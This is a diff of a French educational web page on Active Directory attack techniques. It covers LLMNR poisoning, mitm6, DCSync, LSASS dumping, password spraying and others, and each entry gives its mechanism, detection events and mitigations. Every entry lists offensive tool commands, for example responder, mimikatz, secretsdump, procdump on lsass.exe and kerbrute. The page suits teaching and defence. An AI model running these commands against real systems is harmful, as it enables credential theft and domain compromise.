       <h2>LLMNR, NBT-NS &amp; mDNS</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Quand un nom ne se résout pas par DNS, Windows demande au voisinage : LLMNR, NBT-NS, mDNS. On répond « c&rsquo;est moi » à la place du vrai serveur, et le poste s&rsquo;authentifie chez nous de lui-même.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/empoisonnement-llmnr.html" title="Empoisonnement LLMNR — « c&#39;est moi, PARTAGE01 »" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/empoisonnement-llmnr.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">LLMNR, NBT-NS et mDNS sont des protocoles de secours, sans aucune authentification : la première réponse l&rsquo;emporte.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être sur le même segment réseau que la victime. Aucun compte.</div>
+      <div class="ad-point"><strong>Butin</strong> : un NetNTLMv2 — un défi scellé, à casser, ou une négociation à relayer.</div>
+      <div class="ad-point">Attention : le NetNTLMv2 n&rsquo;est <strong>pas</strong> le hash NTLM. Il ne sert qu&rsquo;ici, pas en Pass-the-Hash.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4776</strong> (validation NTLM) depuis un hôte inattendu ; outils de détection d&rsquo;empoisonnement (Répondeur suspect, réponses multiples au même nom).</div>
+      <div class="ad-point"><strong>Parade</strong> : désactiver LLMNR et NBT-NS par GPO, bloquer mDNS à la frontière, mots de passe solides.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>responder -I eth0</code> — récolte les NetNTLMv2 ; <code>-wd</code> sert en plus un WPAD.</div>
+      <div class="ad-point"><code>inveigh</code> côté Windows.</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-mitm6" aria-labelledby="ad-t-mitm6" data-panneau="mitm6">
       <h2>mitm6</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Windows préfère IPv6 pour le DNS dès qu&rsquo;un routeur l&rsquo;annonce. On annonce le nôtre en DHCPv6 : le poste nous prend pour serveur DNS, on ne répond qu&rsquo;au nom « wpad », et son authentification NTLM finit dans notre filet.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/mitm6.html" title="mitm6 — prendre le DNS par DHCPv6" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/mitm6.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">DHCPv6 n&rsquo;est pas signé, et Windows lui donne la priorité sur la configuration IPv4 dès qu&rsquo;une annonce arrive.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être sur le même segment réseau. Aucun compte.</div>
+      <div class="ad-point"><strong>Butin</strong> : une négociation NTLM, à relayer vers le LDAP du domaine (d&rsquo;où RBCD).</div>
+      <div class="ad-point">Le relais vers LDAPS ne passe que si la liaison de canal LDAP n&rsquo;est pas exigée.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Annonces DHCPv6 inattendues ; requêtes WPAD vers un hôte inconnu.</div>
+      <div class="ad-point"><strong>Parade</strong> : « DHCPv6 Guard » sur les commutateurs, IPv6 désactivé s&rsquo;il n&rsquo;est pas utilisé, WPAD désactivé.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>mitm6 -d domaine.lab</code></div>
+      <div class="ad-point"><code>ntlmrelayx.py -6 -t ldaps://dc01.domaine.lab -wh wpad.domaine.lab</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-adidns" aria-labelledby="ad-t-adidns" data-panneau="adidns">
       <h2>ADIDNS</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le DNS d&rsquo;un domaine Active Directory est… Active Directory. Tout utilisateur authentifié peut y créer des enregistrements. On y inscrit le nôtre pour un nom que les postes cherchent, et ils viennent s&rsquo;authentifier chez nous — sans aucun empoisonnement sur le réseau.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/adidns.html" title="ADIDNS — détourner le DNS depuis LDAP" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/adidns.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les enregistrements DNS sont des objets de l&rsquo;annuaire (<code>dNSNode</code>), créables par LDAP : les droits par défaut des utilisateurs authentifiés le permettent.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : un compte du domaine. Le trafic reste sur le DNS officiel : plus discret qu&rsquo;un Responder.</div>
+      <div class="ad-point"><strong>Butin</strong> : une négociation NTLM pour chaque nom détourné.</div>
+      <div class="ad-point">Le joker <code>*</code> attrape tous les noms qui n&rsquo;existent pas : encore plus efficace qu&rsquo;un nom précis.</div>
+      <div class="ad-point">Le nom <code>wpad</code> est bloqué par défaut par la liste de blocage globale du DNS Windows — le joker <code>*</code> ou un autre nom passent.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>5136</strong> sur des objets <code>dNSNode</code> — notamment la création du joker <code>*</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : durcir les droits sur la zone, conserver la liste de blocage globale, surveiller le joker.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>dnstool.py -u domaine\utilisateur -p mdp --record '*' --action add --data hôte-attaquant dc01.domaine.lab -r</code></div>
+      <div class="ad-point">PowerMad pour les variantes</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-wpad" aria-labelledby="ad-t-wpad" data-panneau="wpad">
       <h2>WPAD</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un poste cherche automatiquement un fichier <code>wpad.dat</code> pour configurer son proxy. Si l&rsquo;on répond à sa place, tout son trafic HTTP passe par nous — et la première réponse 401 lui fait envoyer son NTLM.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/wpad.html" title="WPAD — le proxy que le poste choisit tout seul" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/wpad.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">La découverte automatique de proxy est active par défaut sur les postes Windows.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : répondre au nom <code>wpad</code> — par empoisonnement LLMNR, mitm6, ADIDNS ou rogue DHCP.</div>
+      <div class="ad-point"><strong>Butin</strong> : le trafic web du poste (et ses secrets en clair), plus son NTLM.</div>
+      <div class="ad-point">WPAD n&rsquo;est pas une attaque isolée : c&rsquo;est la <strong>cible</strong> des trois techniques précédentes.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Requêtes <code>wpad</code> vers un hôte inconnu.</div>
+      <div class="ad-point"><strong>Parade</strong> : désactiver WPAD par GPO, bloquer le nom en DNS.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>responder -I eth0 -wd</code> — sert le WPAD en plus du poison</div>
+      <div class="ad-point">mitm6 pour la variante DHCPv6</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-dcsync" aria-labelledby="ad-t-dcsync" data-panneau="dcsync">
       <h2>DCSync</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">On se fait passer pour un contrôleur de domaine auprès d&rsquo;un vrai, et on lui demande de nous répliquer les mots de passe du domaine. Il envoie les hashes de tous les comptes — <code>krbtgt</code> compris — sans rien écrire dans l&rsquo;annuaire.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/dcsync.html" title="DCSync — répliquer le domaine comme un DC" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/dcsync.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le protocole de réplication (DRSUAPI) ne distingue pas un contrôleur de domaine d&rsquo;un compte qui possède simplement deux droits : <strong>Replicating Directory Changes</strong> et <strong>Replicating Directory Changes All</strong> sur le contexte de nommage du domaine.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : ces deux droits — Domain Admins les a par défaut, mais aussi certains comptes de service (Exchange, sauvegarde) ou des délégations oubliées.</div>
+      <div class="ad-point"><strong>Butin</strong> : tous les hashes NTLM du domaine, la clé AES de <code>krbtgt</code>, l&rsquo;historique des mots de passe.</div>
+      <div class="ad-point"><strong>Discrétion</strong> : rien n&rsquo;est écrit dans l&rsquo;annuaire. Seuls les journaux du DC trahissent l&rsquo;opération.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4662</strong> : accès à un objet avec les droits de réplication (GUID <code>1131f6aa-9c07-11d1-f79e-808316c16e89</code> et <code>1131f6ad-9c07-11d1-f79e-808316c16e89</code>), depuis un hôte qui n&rsquo;est pas un DC.</div>
+      <div class="ad-point">Requêtes de réplication DRSUAPI vers un DC depuis un poste ordinaire.</div>
+      <div class="ad-point"><strong>Parade</strong> : auditer les deux droits de réplication (BloodHound), retirer ceux des comptes de service, activer les détections de Defender for Identity.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">Impacket <strong>secretsdump</strong> avec l&rsquo;option <code>-just-dc</code> : on passe le compte, son mot de passe ou son hash, et l&rsquo;adresse du DC.</div>
+      <div class="ad-point">mimikatz <code>lsadump::dcsync /domain:domaine.lab /user:krbtgt</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-ntdsdit" aria-labelledby="ad-t-ntdsdit" data-panneau="ntdsdit">
       <h2>Extraction de ntds.dit</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avec un accès administrateur à un contrôleur de domaine — ou à sa sauvegarde — on copie la base <code>ntds.dit</code> et la ruche <code>SYSTEM</code>, puis on extrait tous les hashes hors ligne. Le DC ne voit passer qu&rsquo;une copie de fichier.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/ntdsdit.html" title="ntds.dit — la base des mots de passe" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/ntdsdit.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les mots de passe de la base sont chiffrés avec une clé stockée dans la ruche <code>SYSTEM</code> : les deux fichiers ensemble donnent tout le domaine, sans toucher au réseau.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être administrateur d&rsquo;un DC — ou avoir accès à une <strong>sauvegarde</strong> de DC.</div>
+      <div class="ad-point"><strong>Butin</strong> : tous les hashes, l&rsquo;historique des mots de passe, la clé de <code>krbtgt</code>.</div>
+      <div class="ad-point">À distinguer de <strong>DCSync</strong> : ici on lit un fichier, là-bas on demande poliment au DC de répliquer.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Créations de clichés instantanés (<code>vssadmin</code>, <code>wbadmin</code>) et lectures de <code>ntds.dit</code> sur un DC.</div>
+      <div class="ad-point"><code>ntdsutil</code> en mode IFM hors usage légitime de sauvegarde.</div>
+      <div class="ad-point"><strong>Parade</strong> : restreindre l&rsquo;accès aux DC et aux sauvegardes, traiter les serveurs de sauvegarde comme Tier 0.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>ntdsutil &quot;ac i ntds&quot; &quot;ifm&quot; &quot;create full&quot; q q</code></div>
+      <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gpp-cpassword" aria-labelledby="ad-t-gpp-cpassword" data-panneau="gpp-cpassword">
       <h2>GPP cpassword</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Avant 2014, les préférences de stratégie de groupe permettaient de définir un mot de passe (compte local, tâche planifiée). Il était stocké dans SYSVOL, chiffré avec une clé AES publiée par Microsoft. Tout le domaine peut le lire — et le déchiffrer.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/gpp-cpassword.html" title="GPP cpassword — le mot de passe dans SYSVOL" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/gpp-cpassword.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">SYSVOL est lisible par tous les utilisateurs authentifiés, et la clé de chiffrement a été publiée par Microsoft même après le correctif : un cpassword oublié se déchiffre en une ligne.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : n&rsquo;importe quel compte du domaine. Aucun droit particulier.</div>
+      <div class="ad-point"><strong>Butin</strong> : le mot de passe en clair — souvent le même compte admin local sur toutes les machines.</div>
+      <div class="ad-point">Le correctif <strong>MS14-025</strong> (2014) empêche d&rsquo;en créer de nouveaux, mais n&rsquo;efface pas les fichiers existants.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Lire tous les <code>*.xml</code> de SYSVOL et chercher <code>cpassword</code> (script d&rsquo;audit, Get-GPPPassword).</div>
+      <div class="ad-point"><strong>Parade</strong> : supprimer les fichiers GPP concernés, changer les mots de passe exposés, vérifier les autres partages de GPO.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">PowerSploit <strong>Get-GPPPassword</strong></div>
+      <div class="ad-point"><code>gpp-decrypt &lt;valeur-cpassword&gt;</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-laps" aria-labelledby="ad-t-laps" data-panneau="laps">
       <h2>LAPS</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">LAPS stocke le mot de passe de l&rsquo;administrateur local de chaque machine… dans un attribut de l&rsquo;annuaire. Quiconque peut lire cet attribut devient administrateur local sur tous les postes concernés — et tout se joue dans les droits LDAP.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/laps.html" title="LAPS — l&#39;annuaire comme trousseau" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/laps.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">LAPS résout un vrai problème — un mot de passe local différent par machine — mais repose sur les droits LDAP : une délégation trop large, et tout le monde devient admin local.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : droit de lecture sur <code>ms-Mcs-AdmPwd</code> (LAPS hérité) ou <code>msLAPS-Password</code> (Windows LAPS).</div>
+      <div class="ad-point"><strong>Butin</strong> : les mots de passe admin locaux ; avec la rotation désactivée, ils durent des mois.</div>
+      <div class="ad-point">Dans la pratique, des groupes entiers (« help desk ») ont souvent le droit de lecture sur tout le domaine.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4662</strong> sur l&rsquo;attribut LAPS, pour des comptes qui n&rsquo;administrent pas les postes.</div>
+      <div class="ad-point">Journal <code>Microsoft-Windows-LAPS/Operational</code> côté postes.</div>
+      <div class="ad-point"><strong>Parade</strong> : Windows LAPS avec droits précis, rotation activée, audit des lectures.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><strong>LAPSToolkit</strong> : <code>Find-LAPSDelegatedGroups</code>, <code>Get-LAPSComputers</code></div>
+      <div class="ad-point">PowerView <code>Get-DomainObject -Identity poste01 -Properties ms-Mcs-AdmPwd</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-gmsa" aria-labelledby="ad-t-gmsa" data-panneau="gmsa">
       <h2>gMSA</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un compte de service géré (gMSA) a un mot de passe géré par le contrôleur de domaine. Les comptes autorisés peuvent le lire. Avec un droit d&rsquo;écriture sur le gMSA, on s&rsquo;ajoute à la liste — puis on le lit.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/gmsa.html" title="gMSA — lire le mot de passe d&#39;un service" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/gmsa.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Le mot de passe du gMSA est stocké dans un attribut, protégé par la liste <code>msDS-GroupMSAMembership</code> — qui se modifie par LDAP comme n&rsquo;importe quelle propriété.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : être dans la liste autorisée, ou <code>GenericWrite</code> / <code>GenericAll</code> sur le gMSA pour s&rsquo;y ajouter.</div>
+      <div class="ad-point"><strong>Butin</strong> : le hash NTLM du compte de service, donc ses droits (souvent élevés sur la base ou l&rsquo;application).</div>
+      <div class="ad-point">À ne pas confondre avec les <strong>dMSA</strong> de Server 2025 et l&rsquo;attaque BadSuccessor : autre attribut, autre mécanisme.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4662</strong> sur <code>msDS-ManagedPassword</code> depuis un hôte qui n&rsquo;exécute pas le service.</div>
+      <div class="ad-point"><strong>5136</strong> sur <code>msDS-GroupMSAMembership</code>.</div>
+      <div class="ad-point"><strong>Parade</strong> : restreindre qui peut lire, auditer les droits sur les gMSA, mots de passe rotés automatiquement (par défaut).</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>gMSADumper.py -d domaine.lab -u utilisateur -p motdepasse -l dc01.domaine.lab</code></div>
+      <div class="ad-point">PowerView <code>Get-DomainGMSA</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-lsass" aria-labelledby="ad-t-lsass" data-panneau="lsass">
       <h2>Dump de LSASS</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Le processus LSASS détient les secrets des sessions de la machine : hashes NTLM, tickets Kerberos, parfois mots de passe en clair. Administrateur du poste, on les lui extirpe — et tout ce qui s&rsquo;est connecté ici devient à nous.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/lsass.html" title="LSASS — les secrets des sessions locales" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/lsass.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">LSASS a besoin de ces secrets en clair pour authentifier les sessions. <code>SeDebugPrivilege</code> — donc le statut administrateur — suffit pour lire sa mémoire.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur local (ou SYSTEM) sur la machine.</div>
+      <div class="ad-point"><strong>Butin</strong> : tout ce qui est connecté ou s&rsquo;est connecté ici — administrateurs du domaine compris.</div>
+      <div class="ad-point">Un poste où un admin du domaine ouvre une session est une cible en or : la « workstation attack ».</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point">Accès au processus <code>lsass.exe</code> par un processus inattendu (Sysmon, événement 10 <code>ProcessAccess</code> avec <code>GrantedAccess</code> en écriture).</div>
+      <div class="ad-point">Fichiers <code>.dmp</code> inattendus sur disque.</div>
+      <div class="ad-point"><strong>Parade</strong> : LSASS en PPL (RunAsPPL), Credential Guard, WDigest désactivé, admins locaux restreints (LAPS).</div>
+      <h3>Outils</h3>
+      <div class="ad-point">mimikatz <code>sekurlsa::logonpasswords</code></div>
+      <div class="ad-point"><code>procdump -ma lsass.exe lsass.dmp</code> puis <code>pypykatz lsa minidump lsass.dmp</code></div>
+      <div class="ad-point"><code>rundll32 comsvcs.dll, MiniDump &lt;pid&gt; dump.dmp full</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-token-impersonation" aria-labelledby="ad-t-token-impersonation" data-panneau="token-impersonation">
       <h2>Impersonation de token</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Sur une machine, chaque session porte un jeton d&rsquo;accès. Avec <code>SeImpersonatePrivilege</code> — typique des comptes de service — un processus peut emprunter le jeton d&rsquo;un autre : celui d&rsquo;un administrateur connecté, par exemple.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/token-impersonation.html" title="Tokens — emprunter la session d&#39;un autre" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/token-impersonation.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les privilèges d&rsquo;emprunt existent pour les services qui doivent agir au nom de leurs clients. Ils ne distinguent pas l&rsquo;usage légitime de l&rsquo;abus.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>SeImpersonatePrivilege</code> ou <code>SeAssignPrimaryTokenPrivilege</code> — les comptes de service (IIS, SQL, WinRM) les ont.</div>
+      <div class="ad-point"><strong>Butin</strong> : agir en tant que l&rsquo;administrateur, sans posséder son mot de passe ni son hash.</div>
+      <div class="ad-point">La famille <strong>Potato</strong> (voir la fiche) automatise exactement cela : forcer un SYSTEM à se faire emprunter.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4624</strong> avec niveau d&rsquo;impersonation « Impersonation » ou « Delegation » pour un processus inattendu.</div>
+      <div class="ad-point">Créations de processus sous une identité différente du service initiateur.</div>
+      <div class="ad-point"><strong>Parade</strong> : retirer les privilèges inutiles, séparer les serveurs, Protected Users.</div>
+      <h3>Outils</h3>
+      <div class="ad-point">Incognito (Metasploit), mimikatz <code>token::elevate</code></div>
+      <div class="ad-point">SharpImpersonation</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-ticket-export" aria-labelledby="ad-t-ticket-export" data-panneau="ticket-export">
       <h2>Export de tickets Kerberos</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Les tickets Kerberos des sessions d&rsquo;une machine sont en mémoire. On les exporte en fichiers, on les injecte ailleurs, et on les utilise tels quels : plus besoin du mot de passe jusqu&rsquo;à leur expiration.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/ticket-export.html" title="Export de tickets — la mémoire Kerberos au complet" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/ticket-export.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Un ticket se présente tel quel au service : il ne lie ni la machine ni la session. Tant qu&rsquo;il est valide, il vaut une session.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : administrateur local ou SYSTEM sur la machine — la mémoire Kerberos de tous les utilisateurs est visible.</div>
+      <div class="ad-point"><strong>Butin</strong> : des tickets de service ; le TGT n&rsquo;est plus conservé en mémoire par défaut depuis Windows 8.1 / Server 2012 R2.</div>
+      <div class="ad-point">La suite est un Pass-the-Ticket — voir la fiche dédiée.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4769</strong> utilisé depuis une machine différente de celle qui a demandé le ticket.</div>
+      <div class="ad-point"><strong>Parade</strong> : Credential Guard, sessions sensibles séparées, durée de vie courte pour les comptes privilégiés.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>Rubeus triage</code> puis <code>Rubeus dump /luid:0x… /nowrap</code></div>
+      <div class="ad-point">mimikatz <code>kerberos::list /export</code></div>
+      <div class="ad-point"><code>ticket_converter</code> pour convertir <code>.kirbi</code> en <code>.ccache</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-password-spraying" aria-labelledby="ad-t-password-spraying" data-panneau="password-spraying">
       <h2>Password spraying</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un seul mot de passe, essayé sur des centaines de comptes. On reste sous le seuil de verrouillage de chacun — et au bout du compte, quelques portes s&rsquo;ouvrent.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/password-spraying.html" title="Password spraying — un mot de passe, N comptes" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/password-spraying.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">Les politiques de verrouillage comptent les échecs <strong>par compte</strong>, pas par mot de passe : un seul essai par compte passe sous le radar de chacun.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : une liste de comptes — énumération LDAP, Kerberos (<code>kerbrute userenum</code>), ou simply LinkedIn.</div>
+      <div class="ad-point"><strong>Butin</strong> : un ou plusieurs comptes valides, souvent sans MFA.</div>
+      <div class="ad-point">Mots de passe classiques de saison (« Compte123 ! » en janvier) : les outils les testent par lots.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4771</strong> / <strong>4625</strong> en rafale sur beaucoup de comptes, depuis peu de sources, avec le même statut de pré-authentification.</div>
+      <div class="ad-point"><strong>Parade</strong> : MFA, listes de mots interdits (Azure AD Password Protection), verrouillage intelligent, surveillance des 4771 par source.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>kerbrute passwordspray -d domaine.lab liste-comptes.txt MotDePasse1</code></div>
+      <div class="ad-point"><code>DomainPasswordSpray.ps1</code></div>
+      <div class="ad-point"><code>spray.sh</code> — gère les délais anti-verrouillage</div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-genericall-groupe" aria-labelledby="ad-t-genericall-groupe" data-panneau="genericall-groupe">
       <h2>GenericAll sur un groupe</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte"><code>GenericAll</code> sur un groupe, c&rsquo;est le contrôle total de son objet. Le plus simple des abus : on s&rsquo;y ajoute soi-même. Sur <code>Domain Admins</code>, c&rsquo;est terminé.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/genericall-groupe.html" title="GenericAll sur un groupe — s&#39;ajouter soi-même" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/genericall-groupe.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
+      <div class="ad-texte">L&rsquo;appartenance à un groupe est un attribut (<code>member</code>) de l&rsquo;objet groupe, qui s&rsquo;écrit par LDAP. <code>GenericAll</code> — comme <code>GenericWrite</code>, <code>WriteProperty</code> sur <code>member</code>, ou <code>Self-Membership</code> — autorise cette écriture.</div>
+      <div class="ad-point"><strong>Prérequis</strong> : <code>GenericAll</code>, <code>GenericWrite</code>, <code>WriteProperty</code> sur <code>member</code>, ou <code>Self-Membership</code> sur le groupe.</div>
+      <div class="ad-point"><strong>Butin</strong> : les droits du groupe — sur <code>Domain Admins</code>, tout le domaine.</div>
+      <div class="ad-point">Le nouveau groupe n&rsquo;apparaît que dans les tickets émis <strong>après</strong> l&rsquo;ajout : d&rsquo;où la demande de ticket.</div>
+      <h3>Comment le détecter</h3>
+      <div class="ad-point"><strong>4728</strong> / <strong>4756</strong> : ajout à un groupe global / universel, pour un compte hors processus légitime.</div>
+      <div class="ad-point"><strong>5136</strong> sur l&rsquo;attribut <code>member</code> d&rsquo;un groupe sensible.</div>
+      <div class="ad-point"><strong>Parade</strong> : auditer qui peut écrire sur les groupes sensibles (BloodHound), surveiller les ajouts, AdminSDHolder les protège déjà.</div>
+      <h3>Outils</h3>
+      <div class="ad-point"><code>net group &quot;Domain Admins&quot; utilisateur /add /domain</code></div>
+      <div class="ad-point">PowerView <code>Add-DomainGroupMember -Identity &quot;Domain Admins&quot; -Members utilisateur</code></div>
     </article>
     <article class="ad-panneau" role="tabpanel" id="ad-p-droits-ordinateur" aria-labelledby="ad-t-droits-ordinateur" data-panneau="droits-ordinateur">
       <h2>Droits d&#39;écriture sur un ordinateur</h2>
-      <p class="ad-panneau__etat ad-panneau__etat--avenir">Fiche à venir</p>
+      <p class="ad-panneau__etat">Schéma animé</p>
+      <div class="ad-texte">Un droit d&rsquo;écriture sur un compte machine ouvre plusieurs portes : y écrire un RBCD, lui ajouter une clé (Shadow Credentials), lire son LAPS si le droit le permet. Toutes mènent à la machine — et l&rsquo;attaquant choisit sa préférée.</div>
+      <div class="ad-schema">
+        <iframe class="ad-schema__cadre" data-src="/diagrams/droits-ordinateur.html" title="Écrire sur un ordinateur — deux chemins vers SRV01" loading="lazy"></iframe>
+        <noscript><p class="ad-schema__secours"><a href="/diagrams/droits-ordinateur.html">Ouvrir le schéma animé</a></p></noscript>
+      </div>
+      <h3>Pourquoi ça marche</h3>
